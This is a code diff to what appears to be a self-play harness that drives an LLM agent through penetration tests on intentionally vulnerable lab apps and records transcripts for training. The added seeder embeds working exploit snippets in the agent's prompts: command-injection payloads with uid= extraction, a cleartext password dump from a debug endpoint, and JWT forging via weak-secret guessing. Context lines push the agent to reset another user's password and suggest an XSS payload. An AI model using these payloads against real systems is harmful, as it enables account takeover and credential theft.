@@ -14,7 +14,8 @@ Jalan:
   ~/llama-ft-env/bin/python -I ~/agentic_selfplay_vllm.py \
      --out ~/transcripts_full.jsonl --episodes 300 --concurrency 32
 """
-import argparse, json, re, threading
+import argparse, json, re, threading, os
+_SMOKE_TEMP = float(os.environ.get("SMOKE_TEMP", "0.7"))
 from concurrent.futures import ThreadPoolExecutor, as_completed
 import requests
 
@@ -914,6 +915,68 @@ def _start_hint(target):
         return " There is a reflected 'name' parameter — go straight for test_param with an XSS payload (\"<script>alert(1)</script>\"). Do NOT probe paths."
     return " Inspect with get_body_summary first to find a parameter, then test it. Avoid guessing paths."
 
+def _exploit_seeder(target, history):
+    """SEEDER EXPLOIT (orkestrasi, bukan jawaban): saat kelas bug canggih kedeteksi & preset tool
+    belum cukup, suntik SKELETON exploit biar model ADAPTASI + EKSEKUSI via run_code.
+    Prinsip sama dgn nudge chain yg bikin chaining 100%: amunisi, bukan kunci jawaban.
+    By-evidence tetap: artefak NYATA (uid=) yg bikin custom_exploit_confirmed, bukan kata 'vulnerable'.
+    TAHAP 1: cmdi (xvwa param 'target' GET; preset default salah param -> run_code custom yg nembus)."""
+    tgt = str(target).lower()
+    if _history_has_flag(history):
+        return ""  # udah ada bukti, nggak perlu seeder
+    seed = ""
+    # --- cmdi: xvwa /cmdi (form param 'target', method GET) ---
+    if "/cmdi" in tgt or ("cmdi" in tgt and ":8086" in tgt):
+        # cek apakah model udah coba run_code; kalau udah tapi gagal, pertajam arah parse
+        tried_code = any(h.get("tool") == "run_code" for h in history)
+        base = ("\n\n[SEEDER cmdi] The preset test_cmd_inject often MISSES here (wrong param/method). "
+                "WRITE your own exploit with run_code and ADAPT it to THIS target — don't copy blindly. "
+                "This form uses GET with param 'target' (a ping box). Inject an OS command and PRINT the real uid= line:\n"
+                "  import requests, re\n"
+                "  u = \"%s\"\n"
+                "  for p in [\"127.0.0.1; id\", \"127.0.0.1 | id\", \"127.0.0.1 && id\", \"$(id)\"]:\n"
+                "      r = requests.get(u, params={\"target\": p}, timeout=8)\n"
+                "      m = re.search(r\"uid=\\d+\\([^)]*\\)\\s+gid=\\d+[^<\\n]*\", r.text)\n"
+                "      if m:\n"
+                "          print(\"CMDI OK payload=%%s -> %%s\" %% (p, m.group(0))); break\n"
+                "  else:\n"
+                "      print(\"no uid= in any payload\")\n"
+                "A printed uid=...gid=... is custom_exploit_confirmed. Printing 'vulnerable' proves NOTHING." % target)
+        if tried_code:
+            base += ("\n[SEEDER cmdi+] Your last run_code had no artefact. Check: right param name ('target'), "
+                     "GET not POST, and PARSE r.text for the uid= regex — print the matched group, not a boolean.")
+        seed += base
+    # --- IDOR / sensitive-data-exposure via run_code: endpoint _debug bocorin semua creds ---
+    if ("/users/v1" in tgt or ":5000" in tgt) and not _history_has_flag(history):
+        seed += ("\n\n[SEEDER idor-leak] VAmPI leaks ALL user passwords at /users/v1/_debug (classic). "
+                 "Write run_code to pull it and PRINT the cleartext creds — adapt if the path differs:\n"
+                 "  import requests\n"
+                 "  r = requests.get(\"http://localhost:5000/users/v1/_debug\", timeout=6)\n"
+                 "  print(r.text)   # dump of username/email/password for every user\n"
+                 "Two+ printed password fields = custom_exploit_confirmed (leaked_creds). 'vulnerable' alone is NOT proof.")
+    # --- JWT forge / weak-secret (token captured) ---
+    tok_seen = None
+    for h in history:
+        mm = re.search(r"eyJ[A-Za-z0-9_\\-]{8,}\\.[A-Za-z0-9_\\-]{8,}\\.[A-Za-z0-9_\\-]{4,}", str(h.get("result","")))
+        if mm: tok_seen = mm.group(0); break
+    if tok_seen and (":8888" in tgt or "/users/v1" in tgt or "login" in tgt):
+        seed += ("\n\n[SEEDER jwt-forge] You have a JWT. Try to FORGE an admin token with a weak secret, run_code:\n"
+                 "  import jwt\n"
+                 "  t = \"%s\"\n"
+                 "  body = jwt.decode(t, options={\"verify_signature\": False})\n"
+                 "  print(\"claims:\", body)\n"
+                 "  for secret in [\"secret\",\"key\",\"vampi\",\"changeme\",\"jwt_secret\",\"supersecret\",\"password\",\"admin\"]:\n"
+                 "      try:\n"
+                 "          jwt.decode(t, secret, algorithms=[\"HS256\"])\n"
+                 "          body[\"sub\"]=\"admin\"; body[\"admin\"]=True\n"
+                 "          forged = jwt.encode(body, secret, algorithm=\"HS256\")\n"
+                 "          print(\"FORGED_JWT:\", forged); break\n"
+                 "      except Exception: pass\n"
+                 "  else: print(\"no weak secret matched\")\n"
+                 "A printed FORGED_JWT (valid eyJ... token) = custom_exploit_confirmed (jwt_token)." % tok_seen)
+    return seed
+
+
 def run_episode(target, ep_id):
     messages = [{"role": "system", "content": SYSTEM},
                 {"role": "user", "content": "Authorized lab target URL: %s\nBegin. One JSON object.%s" % (target, _start_hint(target))}]
@@ -949,7 +1012,7 @@ def run_episode(target, ep_id):
 
     for step in range(1, MAX_STEPS + 1):
         try:
-            raw = vllm_chat(messages, max_tokens=420, temperature=0.7)
+            raw = vllm_chat(messages, max_tokens=420, temperature=_SMOKE_TEMP)
         except Exception as e:
             history.append({"step": step, "error": str(e)}); break
         obj = extract_json(raw)
@@ -1064,7 +1127,7 @@ def run_episode(target, ep_id):
                 # sudah punya token -> dorong PUT korban
                 nudge += ("\n\n[CHAIN] You HAVE a token now. Final step: call http PUT %s/users/v1/%s/password "
                           "with args headers={\"Authorization\":\"Bearer $TOKEN\"}, json={\"password\":\"hacked123\"}, "
-                          "actor=\"atk\", victim=\"%s\". Changing ANOTHER user's password (204) proves broken_object_auth_confirmed. Use /password (NOT /email). Use the FULL url exactly." % (VAMPI, vic, tokm.group(1), vic))
+                          "actor=\"atk\", victim=\"%s\". Changing ANOTHER user's password (204) proves broken_object_auth_confirmed. Use /password (NOT /email). Use the FULL url exactly." % (VAMPI, vic, vic))
             elif did_register:
                 nudge += ("\n\n[CHAIN] You registered. Now LOGIN to get the token: http POST %s/users/v1/login "
                           "json={\"username\":\"atk\",\"password\":\"Passw0rd!1\"}. Read auth_token, then http PUT %s/users/v1/%s/password json={\"password\":\"hacked123\"} with that token to attack %s." % (VAMPI, VAMPI, vic, vic))
@@ -1094,6 +1157,7 @@ def run_episode(target, ep_id):
                           "Then login (same email), grab the token, then test_idor orders/1 id_values=[1,2,3,4,5] with it. "
                           "Stop guessing paths / run_code." % (crapi_email, crapi_number))
         if stuck >= 3: nudge += "\n\n[GUARD] You are stuck repeating vectors. CONCLUDE NOW based on evidence so far."
+        nudge += _exploit_seeder(target, history)   # SEEDER exploit canggih (cmdi dulu)
         if "ERROR: unknown tool" in result: nudge += "\n\n[GUARD] That tool does not exist. Use ONLY: get_headers, get_body_summary, probe_path, test_param, test_login, test_cookie_jwt, test_idor, test_mass_assignment, test_cmd_inject, test_graphql, http, fuzz, run_code."
         if step >= MAX_STEPS - 1: nudge += "\n\n[GUARD] Almost out of steps. CONCLUDE NOW."
         elif len(attempts) >= 3: nudge += "\n\n[attempts:\n" + "\n".join("- " + a for a in attempts[-5:]) + "\nSwitch vuln class, try run_code, or conclude.]"
